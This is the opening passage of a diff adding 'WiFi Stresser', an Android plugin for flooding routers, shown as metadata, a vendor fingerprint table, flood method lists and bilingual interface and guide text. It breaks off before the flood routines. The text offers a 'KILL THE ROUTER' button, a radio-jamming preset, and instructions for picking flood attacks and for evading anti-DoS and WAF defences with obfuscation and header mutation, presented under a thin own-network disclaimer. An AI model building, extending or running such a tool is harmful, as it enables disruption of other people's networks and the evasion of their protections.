@@ -1,0 +1,2564 @@
+__id__ = "wifi_stresser"
+__name__ = "WiFi Stresser"
+__version__ = "4.2.0"
+__author__ = "pixel_floppa & Cronus"
+__description__ = "Wi-Fi resilience audit, final build (Bypass 5.1, custom presets, verified limits, 40+ vendor fingerprint, RU/EN)"
+__icon__ = "rounded:wifi_off"
+__library__ = False
+__design_library__ = False
+__dependencies__ = []
+__permissions__ = ["internet", "files", "shell", "root", "shizuku", "wifi", "download"]
+
+import threading
+import socket
+import struct
+import time
+import random
+import json
+import csv
+import os
+import re
+import shlex
+
+try:
+    import resource
+except Exception:
+    resource = None
+try:
+    import ssl as _ssl
+except Exception:
+    _ssl = None
+try:
+    threading.stack_size(128 * 1024)
+except Exception:
+    pass
+
+HTTP_PATHS = ["/", "/login", "/cgi-bin/luci", "/api/v1/status", "/setup.html",
+              "/index.html", "/status", "/service.cgi", "/rootDesc.xml",
+              "/igd.xml", "/device.xml", "/admin", "/index.htm", "/main.htm",
+              "/userRpm/LoginRpm.htm"]
+COMMON_AUDIT_PORTS = [(80, "HTTP"), (443, "HTTPS"), (53, "DNS"), (8080, "Web-Alt"),
+                      (1900, "SSDP/UPnP"), (5000, "UPnP Web"), (5351, "NAT-PMP"), (7547, "TR-069")]
+JUNK_PAYLOADS = [os.urandom(size) for size in [128, 256, 512, 768, 1024]]
+REAL_DOMAINS = [b"google", b"yandex", b"mail", b"vk", b"ok", b"youtube", b"github",
+                b"stackoverflow", b"reddit", b"wikipedia", b"facebook", b"twitter",
+                b"instagram", b"tiktok", b"telegram", b"amazon", b"apple",
+                b"microsoft", b"netflix", b"spotify"]
+TLD_LIST = [b"com", b"net", b"org", b"xyz", b"biz", b"io", b"app", b"dev", b"ru", b"local"]
+VENDOR_SIGNATURES = [
+    ("Keenetic", ["keenetic", "ndms", 'realm="keenetic"', "/api/ndm/"]),
+    ("MikroTik", ["mikrotik", "routeros", 'realm="mikrotik"', "webfig"]),
+    ("ASUS", ["asuswrt", "asus router", "mini_httpd", 'realm="asus"']),
+    ("TP-Link", ["tp-link", "tplink", "tplinklogin.net", "tplinkwifi.net"]),
+    ("Huawei", ["huawei", "home gateway", "hg8245", "hg659", "ws7100"]),
+    ("Zyxel", ["zyxel", "zywall", "nebula"]),
+    ("D-Link", ["d-link", "dlink", "dir-", "dsl-"]),
+    ("Cudy", ["cudy", "cudy router", "/cgi-bin/luci/cudy/", "<title>cudy"]),
+    ("Xiaomi", ["xiaomi", "miwifi", "mi router", "miwifi.com"]),
+    ("Tenda", ["tenda", "tendawifi.com"]), ("Mercusys", ["mercusys"]), ("Netis", ["netis"]),
+    ("Linksys", ["linksys", "linksyssmartwifi.com"]),
+    ("Netgear", ["netgear", "genie", "readyshare"]),
+    ("Ubiquiti", ["ubnt", "unifi", "airos", "airmax"]),
+    ("GL.iNet", ["gl-inet", "glinet"]), ("Ruijie / Reyee", ["ruijie", "reyee"]),
+    ("DrayTek", ["draytek", "vigor"]), ("Synology Router", ["synology", "dsm"]),
+    ("Fritz!Box", ["fritzbox", "avm", "fritz!os"]),
+    ("Arris / CommScope", ["arris", "commscope", "surfboard"]),
+    ("Technicolor / Thomson", ["technicolor", "thomson"]),
+    ("Sercomm", ["sercomm"]), ("Arcadyan", ["arcadyan"]), ("Sagemcom", ["sagemcom"]),
+    ("Comtrend", ["comtrend"]), ("ZTE", ["zte", "zxhn"]),
+    ("Nokia / Alcatel-Lucent", ["nokia", "alcatel-lucent", "alu"]),
+    ("Cisco", ["cisco", "cisco systems"]), ("Juniper", ["juniper", "junos"]),
+    ("Fortinet", ["fortinet", "fortigate"]), ("Palo Alto", ["pan-os", "paloalto"]),
+    ("Sophos", ["sophos", "xg firewall"]), ("WatchGuard", ["watchguard"]),
+    ("Aruba / HP", ["aruba", "hp procurve"]), ("Ruckus", ["ruckus", "ruckuswireless"]),
+    ("Cambium", ["cambium", "cnmaestro"]), ("Teltonika", ["teltonika", "rutxxx"]),
+    ("Peplink", ["peplink", "balance"]), ("Eltex", ["eltex"]), ("Qtech", ["qtech"]),
+    ("SNR", ["snr"]), ("iKuai", ["ikuai"]), ("OpenWrt", ["openwrt", "luci"]),
+    ("DD-WRT", ["dd-wrt", "ddwrt"]), ("Tomato", ["tomato firmware"]),
+    ("pfSense", ["pfsense"]), ("OPNsense", ["opnsense"]),
+]
+IP_REGEX = re.compile(r'^(\d{1,3}\.){3}\d{1,3}$')
+ICMP_POOL = 1
+L2_POOL = 1
+FD_HEADROOM = 64
+L2_THROTTLE_BACKOFF = 30.0
+BYPASS_JITTER_MAX = 0.004
+HARD_MAX_UDP = 4096
+HARD_MAX_TCP = 2048
+PRESET_MAX = 8
+METHODS = ["UDP", "CONNECT", "HTTP", "Hold", "Slowloris", "SlowBody", "SlowRead",
+           "UPnP XML", "SSDP", "DNS Flood", "ICMP", "L2 (Root)", "Mixed"]
+MIX_KEYS = ["udp", "connect", "http", "hold", "slowloris", "slowbody", "slowread",
+            "upnp", "ssdp", "dns", "l2", "icmp"]
+MIX_DEFS = [("udp", "v_udp", "v_udp_sub"), ("dns", "v_dns", "v_dns_sub"),
+            ("ssdp", "v_ssdp", "v_ssdp_sub"), ("upnp", "v_upnp", "v_upnp_sub"),
+            ("icmp", "v_icmp", "v_icmp_sub"), ("l2", "v_l2", "v_l2_sub"),
+            ("connect", "v_con", "v_con_sub"), ("http", "v_http", "v_http_sub"),
+            ("hold", "v_hold", "v_hold_sub"), ("slowloris", "v_slor", "v_slor_sub"),
+            ("slowbody", "v_slbo", "v_slbo_sub"), ("slowread", "v_slrd", "v_slrd_sub")]
+
+I18N = {
+    "ru": {
+        "set_udp": "UDP потоки", "set_tcp": "TCP потоки",
+        "set_thr": "Игнорировать троттлинг", "set_thr_sub": "Не снижать частоту отправки при нагреве",
+        "vendor_lbl": "🎭 Вендор: {v}", "vendor_unknown": "Не определён",
+        "vendor_timeout": "Не отвечает (фильтр)", "vendor_err": "Ошибка: {e}",
+        "presets_lbl": "⚡ Пресеты нагрузки", "preset_radio": "Радиоэфир",
+        "diag_lbl": "🔍 Диагностика цели", "guide_btn": "📖 Гайд",
+        "btn_autoip": "🎯 Авто-IP", "btn_ping": "⚡ Пинг", "btn_ports": "🔍 Порты", "btn_fp": "🎭 Fingerprint",
+        "btn_priv": "🔄 Обновить права", "btn_grant": "🔑 Грант Shizuku",
+        "ping_idle": "Нажми «Пинг» для проверки связи", "ping_checking": "⏳ Проверка связи...",
+        "mode_lbl": "Режим стресс-теста", "btn_mix_cfg": "⚙️ Настроить связку (Mixed)",
+        "params_lbl": "Параметры цели и времени",
+        "lbl_gw": "Шлюз (IP роутера)", "lbl_port": "Порт (1-65535)", "lbl_dur": "Время (сек)",
+        "quick_lbl": "Быстрый выбор времени:",
+        "d_15": "15с", "d_30": "30с", "d_60": "60с", "d_120": "2 мин", "d_300": "5 мин", "d_inf": "∞",
+        "sl_udp": "UDP потоки: {n}", "sl_tcp": "TCP потоки: {n}",
+        "sw_bypass": "🛡️ Bypass 5.1 (WPA3/WAF)", "sw_bypass_sub": "URL obfuscation + jitter + header-case + TTL",
+        "sw_thr": "Игнорировать троттлинг", "sw_thr_sub": "Максимальная производительность без микропауз",
+        "btn_start": "🚀 Запустить stress", "btn_stop": "⏹ Остановить",
+        "stat_lbl": "📊 Статистика", "pps_unit": " пак/с", "socks_lbl": "🪝 Удержано сокетов: {n}", "socks_unit": " сок",
+        "vit_lbl": "🩺 Живучесть Wi-Fi: {s}", "vit_idle": "ожидание запуска", "vit_measuring": "идёт замер...",
+        "timer_inf_run": "⏳ Работает: ∞", "timer_left": "⏳ Осталось: {t} сек (из {d}с)", "dur_lbl": "⏱️ Длительность: {d}",
+        "active_lbl": "Активно: {m} ({n} потоков)", "idle_lbl": "Статус: ожидание запуска",
+        "graph_lbl": "📈 График PPS (последние 10 замеров)", "graph_none": "Нет данных",
+        "hist_lbl": "📜 История сессий", "hist_all": "📖 Все сессии", "pkts_unit": " пак",
+        "log_lbl": "📋 Журнал событий", "btn_export": "📤 Экспорт", "btn_clear": "Очистить",
+        "log_empty": "Событий нет. Выбери пресет или запусти аудит.",
+        "btn_kill": "💥 ПОЛОЖИТЬ РОУТЕР (SUPER KILLER)",
+        "disclaimer": "⚠️ Инструмент для аудита устойчивости собственных локальных сетей. Финальная сборка.",
+        "vit_protect": "🛡️ Защита активна (Anti-DoS / порт фильтруется)",
+        "vit_dead": "🔴 В коме (100% потерь · таймаут)",
+        "vit_good": "🟢 Отличная (avg {ms} ms · потерь 0%)", "vit_lag": "🟡 Проседает (avg {ms} ms)",
+        "vit_over": "🟠 Перегружен (avg {ms} ms · потери {loss}%)",
+        "ping_ok": "✅ Шлюз отвечает · {ms} ms (порт {p} открыт)",
+        "ping_closed": "⚠️ Шлюз в сети ({ms} ms), но порт {p} закрыт", "ping_fail": "❌ Нет ответа от {h}",
+        "fp_running": "🎭 Определяю вендор...", "scan_running": "🔍 Сканирование портов...",
+        "scan_best": "✅ Лучший: {p} ({n}) @ {ms}ms", "scan_none": "⚠️ Открытых портов не найдено",
+        "pre_standard": "🎯 Пресет: стандартный роутер (HTTP)", "pre_keenetic": "🛡️ Пресет: защищённый роутер (Bypass 5.1)",
+        "pre_radio": "📡 Пресет: забивание радиоэфира (512 UDP)", "pre_max": "🔥 Пресет: полный стресс-тест (все векторы)",
+        "t_autoip_ok": "🎯 Шлюз: {g}", "t_autoip_fail": "❌ Не удалось определить подсеть",
+        "t_vpn": "⚠️ Отключи Fake-IP VPN для автоопределения",
+        "t_need_l2": "❌ Для L2 нужен Root или Shizuku!", "t_need_icmp": "❌ Для ICMP нужен Root или Shizuku!",
+        "t_shizuku_ask": "🔑 Подтверди окно разрешения Shizuku!", "t_shizuku_ok": "✅ Shizuku активен",
+        "t_shizuku_fail": "❌ Запрос Shizuku не удался. Открой Shizuku Manager.",
+        "t_mix_empty": "❌ Включи хотя бы один вектор в Mixed!",
+        "t_start_mix": "✅ Mixed запущен ({t} TCP + {u} UDP)", "t_start": "✅ {m} запущен ({n} потоков)",
+        "t_stop": "⏹ Остановлено", "t_export_ok": "📋 Отчёт скопирован и сохранён!", "t_export_plain": "📄 Отчёт открыт",
+        "t_ip_bad": "❌ Укажи корректный IP шлюза", "t_priv": "🔄 Права: Shizuku {s} · Root {r}",
+        "l_fp": "Вендор: {v}", "l_scan": "Сканирую порты шлюза {g}...",
+        "l_scan_ok": "Открытые порты: {p}", "l_scan_none": "Открытых TCP-портов нет (строгий фильтр)",
+        "l_ping": "Проверка связи с {h}:{p}...", "l_ping_closed": "Порт {p} закрыт/фильтруется ({e})",
+        "l_ping_fail": "Хост {h} недоступен: {e}",
+        "l_start_mix": "▶️ Mixed старт{b} (TCP: {t}, UDP: {u}) на {g}:{p}",
+        "l_start": "▶️ {m} старт{b} ({n} потоков, {d}) на {g}:{p}",
+        "l_stop": "⏹ Остановка... Итог: {s}", "l_cleanup": "Ресурсы освобождены",
+        "l_shizuku_ask": "🔑 Запрос разрешения Shizuku отправлен",
+        "l_l2_denied": "L2 отклонён: нет прав", "l_icmp_denied": "ICMP отклонён: нет прав",
+        "l_l2_fail": "L2: оболочка отказала ({d})", "l_icmp_fail": "ICMP: оболочка отказала ({d})",
+        "shell_diag": "⚠️ Оболочка: {d}",
+        "subnet_warn": "⚠️ Шлюз {g} не в подсети телефона ({ip}) — нажми Авто-IP",
+        "l_subnet": "⚠️ Шлюз {g} не в подсети телефона ({ip}): пакеты уйдут в пустоту",
+        "l_ip_bad": "Стресс отклонён: невалидный IP",
+        "l_bypass_auto": "⚡ Роутер защищается! Включён авто-обход Bypass 5.1",
+        "l_vit": "Живучесть Wi-Fi: {s}",
+        "l_export_ok": "Отчёт сохранён в Download (JSON/CSV)", "l_export_fail": "Ошибка сохранения: {e}",
+        "l_report": "Отчёт аудита сформирован",
+        "err_refused": "{m}: порт закрыт / сброшен (RST)", "err_timeout": "{m}: таймаут (шлюз перегружен)",
+        "err_unreach": "{m}: сеть недоступна (Wi-Fi потерян)", "err_emfile": "{m}: лимит дескрипторов ОС! Снизь потоки",
+        "err_enobufs": "{m}: буфер сети заполнен", "err_epipe": "{m}: соединение разорвано шлюзом",
+        "err_generic": "{m}: {t} ({e})",
+        "g_title": "Руководство по аудиту", "g_intro_t": "🎯 Что это",
+        "g_intro_b": "WiFi Stresser проверяет твой роутер на прочность изнутри LAN: держит, проседает или падает. Финальная сборка — дальше только аудит, не расширение.",
+        "g_prep_t": "📱 Шаг 1: Подготовка",
+        "g_prep_b": "1. Телефон на Wi-Fi роутера.\n2. VPN выключен (иначе IP 198.18.x.x).\n3. Авто-IP читает default route через shell, fallback probe .1/.254.\n4. Fingerprint — вендор (80/443/8080).\n5. Порты — самый быстрый.\n6. Shizuku ❌ → «Грант Shizuku» и подтверди окно.",
+        "g_att_t": "⚡ Шаг 2: Выбор атаки",
+        "g_att_b": "• UDP/DNS Flood — мусор и NXDOMAIN+реальные домены.\n• HTTP Flood — веб-панель.\n• SSDP M-SEARCH — miniupnpd.\n• Slowloris/SlowBody/SlowRead — выжигают RAM.\n• ICMP Flood — ping flood (Root/Shizuku, 1 поток).\n• L2 Storm — start-scan в эфир (Root/Shizuku, 1 поток, WifiService-throttled).\n• Mixed — всё сразу.",
+        "g_byp_t": "🛡️ Шаг 3: Обход защиты",
+        "g_byp_b": "Статус «Защита активна» → включи Bypass 5.1: обфускация URL, double-encode, HTTP/1.0, X-Original-URL, ротация UA, header-case mutation, shuffled-заголовки, transport jitter, TTL/TCP_NODELAY randomization.",
+        "g_proto_t": "🔐 Протоколы защиты Wi-Fi",
+        "g_proto_b": "WEP мёртв. WPA2-PSK слаб к словарю по рукопожатию. WPA3-SAE стоек, PMF обязателен и блокирует deauth, но НЕ блокирует scan-флуд. Transition Mode = слабое звено WPA2. WPA3 сторожит вход, а не роутер от флуда из LAN.",
+        "g_met_t": "📊 Шаг 4: Чтение результатов",
+        "g_met_b": "PPS — скорость. График — динамика. Живучесть: 🟢/🟡/🟠/🔴/🛡️/📡. «⚠️ Оболочка» — причина отказа Root/Shizuku, logcat не нужен. DENIED-счётчики — отказы по векторам. Экспорт — JSON/CSV в Download.",
+        "g_faq_t": "❓ Частые вопросы",
+        "g_faq_b": "Не падает? Mixed + Bypass 5.1 + L2.\nL2 крутится, но 0? Оболочка отказывает — читай «⚠️ Оболочка».\nL2 медленный? Android режет start-scan системным лимитом.\nПакеты в пустоту? Шлюз не из подсети — жми Авто-IP.\n📡 Самоглушение? Это твой scan-флуд, не кома роутера.",
+        "g_back": "⬅️ Назад",
+        "mx_title": "Конфигурация связки (Mixed)", "mx_sub": "Воркеры чередуют включённые векторы",
+        "mx_udp": "UDP векторы", "mx_tcp": "TCP векторы", "mx_save": "Сохранить и назад",
+        "mx_count": "✅ Включено TCP: {t} · UDP: {u}",
+        "v_udp": "UDP Multi-Socket", "v_udp_sub": "Флуд Junk пакетами",
+        "v_dns": "DNS Flood (Real+NXDOMAIN)", "v_dns_sub": "Микс реальных и случайных доменов",
+        "v_ssdp": "SSDP M-SEARCH", "v_ssdp_sub": "Флуд miniupnpd",
+        "v_upnp": "UPnP SOAP XML", "v_upnp_sub": "Нагрузка парсингом XML",
+        "v_icmp": "ICMP Flood (shell)", "v_icmp_sub": "Root/Shizuku · 1 поток",
+        "v_l2": "L2 Wi-Fi Storm", "v_l2_sub": "Root/Shizuku · 1 поток",
+        "v_con": "TCP Connect Flood", "v_con_sub": "Забивание таблицы NAT",
+        "v_http": "HTTP/1.1 Flood", "v_http_sub": "С обфускацией",
+        "v_hold": "TCP Hold", "v_hold_sub": "Удержание сокетов",
+        "v_slor": "Slowloris", "v_slor_sub": "Медленные заголовки",
+        "v_slbo": "SlowBody", "v_slbo_sub": "Медленное тело POST",
+        "v_slrd": "SlowRead", "v_slrd_sub": "Быстрый запрос, медленное чтение",
+        "rep_title": "Отчёт аудита", "rep_sub": "Отчёт скопирован и сохранён в Download",
+        "rep_lbl": "Отчёт", "rep_back": "⬅️ Назад",
+        "hist_title": "📜 История сессий", "hist_sub": "Последние {n} аудитов", "hist_back": "⬅️ Назад",
+    },
+    "en": {
+        "set_udp": "UDP threads", "set_tcp": "TCP threads",
+        "set_thr": "Ignore throttling", "set_thr_sub": "Do not lower send rate under heat",
+        "vendor_lbl": "🎭 Vendor: {v}", "vendor_unknown": "Not detected",
+        "vendor_timeout": "No reply (filtered)", "vendor_err": "Error: {e}",
+        "presets_lbl": "⚡ Load presets", "preset_radio": "Radio jam",
+        "diag_lbl": "🔍 Target diagnostics", "guide_btn": "📖 Guide",
+        "btn_autoip": "🎯 Auto-IP", "btn_ping": "⚡ Ping", "btn_ports": "🔍 Ports", "btn_fp": "🎭 Fingerprint",
+        "btn_priv": "🔄 Refresh privileges", "btn_grant": "🔑 Grant Shizuku",
+        "ping_idle": "Press Ping to check the link", "ping_checking": "⏳ Checking link...",
+        "mode_lbl": "Stress mode", "btn_mix_cfg": "⚙️ Configure mix (Mixed)",
+        "params_lbl": "Target & time",
+        "lbl_gw": "Gateway (router IP)", "lbl_port": "Port (1-65535)", "lbl_dur": "Time (sec)",
+        "quick_lbl": "Quick time:",
+        "d_15": "15s", "d_30": "30s", "d_60": "60s", "d_120": "2 min", "d_300": "5 min", "d_inf": "∞",
+        "sl_udp": "UDP threads: {n}", "sl_tcp": "TCP threads: {n}",
+        "sw_bypass": "🛡️ Bypass 5.1 (WPA3/WAF)", "sw_bypass_sub": "URL obfuscation + jitter + header-case + TTL",
+        "sw_thr": "Ignore throttling", "sw_thr_sub": "Max performance without micro-pauses",
+        "btn_start": "🚀 Start stress", "btn_stop": "⏹ Stop",
+        "stat_lbl": "📊 Stats", "pps_unit": " pps", "socks_lbl": "🪝 Sockets held: {n}", "socks_unit": " socks",
+        "vit_lbl": "🩺 Wi-Fi vitality: {s}", "vit_idle": "awaiting start", "vit_measuring": "measuring...",
+        "timer_inf_run": "⏳ Running: ∞", "timer_left": "⏳ Left: {t} sec (of {d}s)", "dur_lbl": "⏱️ Duration: {d}",
+        "active_lbl": "Active: {m} ({n} threads)", "idle_lbl": "Status: idle",
+        "graph_lbl": "📈 PPS graph (last 10 samples)", "graph_none": "No data",
+        "hist_lbl": "📜 Session history", "hist_all": "📖 All sessions", "pkts_unit": " pkts",
+        "log_lbl": "📋 Event log", "btn_export": "📤 Export", "btn_clear": "Clear",
+        "log_empty": "No events yet. Pick a preset or start an audit.",
+        "btn_kill": "💥 KILL THE ROUTER (SUPER KILLER)",
+        "disclaimer": "⚠️ Tool for auditing resilience of your own local networks. Final build.",
+        "vit_protect": "🛡️ Protection active (Anti-DoS / port filtered)",
+        "vit_dead": "🔴 Coma (100% loss · timeout)",
+        "vit_good": "🟢 Excellent (avg {ms} ms · 0% loss)", "vit_lag": "🟡 Degrading (avg {ms} ms)",
+        "vit_over": "🟠 Overloaded (avg {ms} ms · {loss}% loss)",
+        "ping_ok": "✅ Gateway replies · {ms} ms (port {p} open)",
+        "ping_closed": "⚠️ Gateway online ({ms} ms) but port {p} closed", "ping_fail": "❌ No reply from {h}",
+        "fp_running": "🎭 Detecting vendor...", "scan_running": "🔍 Scanning ports...",
+        "scan_best": "✅ Best: {p} ({n}) @ {ms}ms", "scan_none": "⚠️ No open ports found",
+        "pre_standard": "🎯 Preset: standard router (HTTP)", "pre_keenetic": "🛡️ Preset: protected router (Bypass 5.1)",
+        "pre_radio": "📡 Preset: radio jam (512 UDP)", "pre_max": "🔥 Preset: full stress (all vectors)",
+        "t_autoip_ok": "🎯 Gateway: {g}", "t_autoip_fail": "❌ Could not detect subnet",
+        "t_vpn": "⚠️ Disable Fake-IP VPN for auto-detect",
+        "t_need_l2": "❌ L2 needs Root or Shizuku!", "t_need_icmp": "❌ ICMP needs Root or Shizuku!",
+        "t_shizuku_ask": "🔑 Confirm the Shizuku permission dialog!", "t_shizuku_ok": "✅ Shizuku active",
+        "t_shizuku_fail": "❌ Shizuku request failed. Open Shizuku Manager.",
+        "t_mix_empty": "❌ Enable at least one vector in Mixed!",
+        "t_start_mix": "✅ Mixed started ({t} TCP + {u} UDP)", "t_start": "✅ {m} started ({n} threads)",
+        "t_stop": "⏹ Stopped", "t_export_ok": "📋 Report copied and saved!", "t_export_plain": "📄 Report opened",
+        "t_ip_bad": "❌ Set a valid gateway IP first", "t_priv": "🔄 Privileges: Shizuku {s} · Root {r}",
+        "l_fp": "Vendor: {v}", "l_scan": "Scanning gateway ports {g}...",
+        "l_scan_ok": "Open ports: {p}", "l_scan_none": "No open TCP ports (strict filter)",
+        "l_ping": "Checking link to {h}:{p}...", "l_ping_closed": "Port {p} closed/filtered ({e})",
+        "l_ping_fail": "Host {h} unreachable: {e}",
+        "l_start_mix": "▶️ Mixed start{b} (TCP: {t}, UDP: {u}) at {g}:{p}",
+        "l_start": "▶️ {m} start{b} ({n} threads, {d}) at {g}:{p}",
+        "l_stop": "⏹ Stopping... Result: {s}", "l_cleanup": "Resources released",
+        "l_shizuku_ask": "🔑 Shizuku permission request sent",
+        "l_l2_denied": "L2 rejected: no privileges", "l_icmp_denied": "ICMP rejected: no privileges",
+        "l_l2_fail": "L2: shell denied ({d})", "l_icmp_fail": "ICMP: shell denied ({d})",
+        "shell_diag": "⚠️ Shell: {d}",
+        "subnet_warn": "⚠️ Gateway {g} not in phone subnet ({ip}) — press Auto-IP",
+        "l_subnet": "⚠️ Gateway {g} not in phone subnet ({ip}): packets go nowhere",
+        "l_ip_bad": "Stress rejected: invalid IP",
+        "l_bypass_auto": "⚡ Router defends itself! Auto Bypass 5.1 enabled",
+        "l_vit": "Wi-Fi vitality: {s}",
+        "l_export_ok": "Report saved to Download (JSON/CSV)", "l_export_fail": "Save error: {e}",
+        "l_report": "Audit report generated",
+        "err_refused": "{m}: port closed / reset (RST)", "err_timeout": "{m}: timeout (gateway overloaded)",
+        "err_unreach": "{m}: network unreachable (Wi-Fi lost)", "err_emfile": "{m}: OS descriptor limit! Lower threads",
+        "err_enobufs": "{m}: network buffer full", "err_epipe": "{m}: connection torn by gateway",
+        "err_generic": "{m}: {t} ({e})",
+        "g_title": "Audit guide", "g_intro_t": "🎯 What this is",
+        "g_intro_b": "WiFi Stresser checks your router from inside the LAN: holds, degrades or dies. Final build — audit only from here, no expansion.",
+        "g_prep_t": "📱 Step 1: Preparation",
+        "g_prep_b": "1. Phone on router Wi-Fi.\n2. VPN off (else 198.18.x.x).\n3. Auto-IP reads default route via shell, fallback probe .1/.254.\n4. Fingerprint for vendor (80/443/8080).\n5. Ports for fastest one.\n6. Shizuku ❌ → Grant Shizuku and confirm.",
+        "g_att_t": "⚡ Step 2: Choosing an attack",
+        "g_att_b": "• UDP/DNS Flood — junk + NXDOMAIN/real domains.\n• HTTP Flood — web panel.\n• SSDP M-SEARCH — miniupnpd.\n• Slowloris/SlowBody/SlowRead — RAM burners.\n• ICMP Flood — ping flood (Root/Shizuku, 1 worker).\n• L2 Storm — start-scan on air (Root/Shizuku, 1 worker, WifiService-throttled).\n• Mixed — everything.",
+        "g_byp_t": "🛡️ Step 3: Bypassing protection",
+        "g_byp_b": "Status Protection active → enable Bypass 5.1: URL obfuscation, double-encode, HTTP/1.0, X-Original-URL, UA rotation, header-case mutation, shuffled headers, transport jitter, TTL/TCP_NODELAY randomization.",
+        "g_proto_t": "🔐 Wi-Fi protection protocols",
+        "g_proto_b": "WEP dead. WPA2-PSK weak to handshake dictionary. WPA3-SAE strong, PMF mandatory and blocks deauth but NOT scan flood. Transition Mode = WPA2 weak link. WPA3 guards entry, not the router against LAN floods.",
+        "g_met_t": "📊 Step 4: Reading results",
+        "g_met_b": "PPS — rate. Graph — dynamics. Vitality 🟢/🟡/🟠/🔴/🛡️/📡. «⚠️ Shell» shows why Root/Shizuku fail — no logcat. DENIED counters show per-vector refusals. Export — JSON/CSV to Download.",
+        "g_faq_t": "❓ FAQ",
+        "g_faq_b": "Won't fall? Mixed + Bypass 5.1 + L2.\nL2 spins but 0? Shell denies — read «⚠️ Shell».\nL2 slow? Android throttles start-scan by design.\nPackets into void? Gateway not in phone subnet — press Auto-IP.\n📡 Self-jam? That's your scan flood, not router coma.",
+        "g_back": "⬅️ Back",
+        "mx_title": "Mixed configuration", "mx_sub": "Workers rotate enabled vectors",
+        "mx_udp": "UDP vectors", "mx_tcp": "TCP vectors", "mx_save": "Save and back",
+        "mx_count": "✅ Enabled TCP: {t} · UDP: {u}",
+        "v_udp": "UDP Multi-Socket", "v_udp_sub": "Junk packet flood",
+        "v_dns": "DNS Flood (Real+NXDOMAIN)", "v_dns_sub": "Mix of real and random domains",
+        "v_ssdp": "SSDP M-SEARCH", "v_ssdp_sub": "miniupnpd flood",
+        "v_upnp": "UPnP SOAP XML", "v_upnp_sub": "XML parsing load",
+        "v_icmp": "ICMP Flood (shell)", "v_icmp_sub": "Root/Shizuku · 1 worker",
+        "v_l2": "L2 Wi-Fi Storm", "v_l2_sub": "Root/Shizuku · 1 worker",
+        "v_con": "TCP Connect Flood", "v_con_sub": "NAT table fill",
+        "v_http": "HTTP/1.1 Flood", "v_http_sub": "With obfuscation",
+        "v_hold": "TCP Hold", "v_hold_sub": "Holding sockets",
+        "v_slor": "Slowloris", "v_slor_sub": "Slow headers",
+        "v_slbo": "SlowBody", "v_slbo_sub": "Slow POST body",
+        "v_slrd": "SlowRead", "v_slrd_sub": "Fast request, slow read",
+        "rep_title": "Audit report", "rep_sub": "Report copied and saved to Download",
+        "rep_lbl": "Report", "rep_back": "⬅️ Back",
+        "hist_title": "📜 Session history", "hist_sub": "Last {n} audits", "hist_back": "⬅️ Back",
+    },
+}
+I18N["ru"].update({
+    "shell_pool": "оболочка: {n} поток (Root/Shizuku)",
+    "mx_count2": "✅ TCP: {t} · UDP: {u} · shell: {s}",
+    "vit_filter": "🛡️ Фильтрация (ICMP жив · TCP/UDP закрыт)",
+    "vit_selfjam": "📡 Самоглушение эфира (scan-флуд) — не кома роутера",
+    "l_throttle": "L2 throttled WifiService — пауза {s}с",
+    "fails_line": "DENIED {n}",
+    "autoip_route": "🎯 Шлюз из route: {g}",
+    "cust_title": "🧩 Свои пресеты", "cust_create": "＋ Создать", "cust_manage": "✎ Управление",
+    "cust_empty": "Своих пресетов нет. Создай первый.",
+    "cust_apply": "Применить", "cust_edit": "Изменить", "cust_delete": "Удалить",
+    "cust_save": "💾 Сохранить пресет", "cust_name": "Имя пресета", "cust_method": "Режим",
+    "cust_udp": "UDP потоки", "cust_tcp": "TCP потоки", "cust_port": "Порт",
+    "cust_bypass": "Bypass 5.1", "cust_mix": "Векторы Mixed",
+    "cust_saved": "✅ Пресет сохранён", "cust_deleted": "🗑 Пресет удалён",
+    "cust_full": "❌ Максимум {n} пресетов", "cust_noname": "❌ Укажи имя пресета",
+    "cust_applied": "🧩 Пресет: {n}",
+    "lim_title": "🎚 Свои лимиты потоков", "lim_sub": "Задай максимум UDP/TCP. Значение проверяется и обрезается по лимиту ОС.",
+    "lim_udp": "Максимум UDP", "lim_tcp": "Максимум TCP",
+    "lim_verified": "Проверенный потолок: UDP ≤ {u} · TCP ≤ {t} (FD ceiling {c})",
+    "lim_save": "💾 Применить лимиты", "lim_saved": "✅ Лимиты сохранены",
+    "lim_clamped": "⚠️ Обрезано до проверенного максимума",
+    "lim_btn": "🎚 Лимиты потоков", "nav_limit": "Лимиты потоков",
+    "l_cap": "⚠️ Сумма потоков обрезана под FD ceiling: UDP {u} / TCP {t}",
+})
+I18N["en"].update({
+    "shell_pool": "shell pool: {n} worker (Root/Shizuku)",
+    "mx_count2": "✅ TCP: {t} · UDP: {u} · shell: {s}",
+    "vit_filter": "🛡️ Filtering (ICMP alive · TCP/UDP closed)",
+    "vit_selfjam": "📡 Radio self-jam (scan flood) — not router coma",
+    "l_throttle": "L2 throttled by WifiService — backing off {s}s",
+    "fails_line": "DENIED {n}",
+    "autoip_route": "🎯 Gateway from route: {g}",
+    "cust_title": "🧩 Custom presets", "cust_create": "＋ Create", "cust_manage": "✎ Manage",
+    "cust_empty": "No custom presets yet. Create the first one.",
+    "cust_apply": "Apply", "cust_edit": "Edit", "cust_delete": "Delete",
+    "cust_save": "💾 Save preset", "cust_name": "Preset name", "cust_method": "Mode",
+    "cust_udp": "UDP threads", "cust_tcp": "TCP threads", "cust_port": "Port",
+    "cust_bypass": "Bypass 5.1", "cust_mix": "Mixed vectors",
+    "cust_saved": "✅ Preset saved", "cust_deleted": "🗑 Preset deleted",
+    "cust_full": "❌ Maximum {n} presets", "cust_noname": "❌ Set a preset name",
+    "cust_applied": "🧩 Preset: {n}",
+    "lim_title": "🎚 Custom thread limits", "lim_sub": "Set your own UDP/TCP maximum. The value is validated and clamped to the OS limit.",
+    "lim_udp": "Max UDP", "lim_tcp": "Max TCP",
+    "lim_verified": "Verified ceiling: UDP ≤ {u} · TCP ≤ {t} (FD ceiling {c})",
+    "lim_save": "💾 Apply limits", "lim_saved": "✅ Limits saved",
+    "lim_clamped": "⚠️ Clamped to verified maximum",
+    "lim_btn": "🎚 Thread limits", "nav_limit": "Thread limits",
+    "l_cap": "⚠️ Thread sum clamped to FD ceiling: UDP {u} / TCP {t}",
+})
+
+
+def is_valid_ip(ip):
+    if not ip or not isinstance(ip, str):
+        return False
+    ip = ip.strip()
+    if not IP_REGEX.match(ip):
+        return False
+    for o in ip.split("."):
+        try:
+            if not (0 <= int(o) <= 255):
+                return False
+        except ValueError:
+            return False
+    return True
+
+
+def generate_random_user_agent():
+    models = ["SM-S928B", "SM-G998B", "Pixel 8 Pro", "Pixel 9", "23127PN0CG", "Redmi Note 13", "NX769J"]
+    plats = [
+        ("Windows NT 10.0; Win64; x64", "chrome"), ("Windows NT 10.0; Win64; x64", "firefox"),
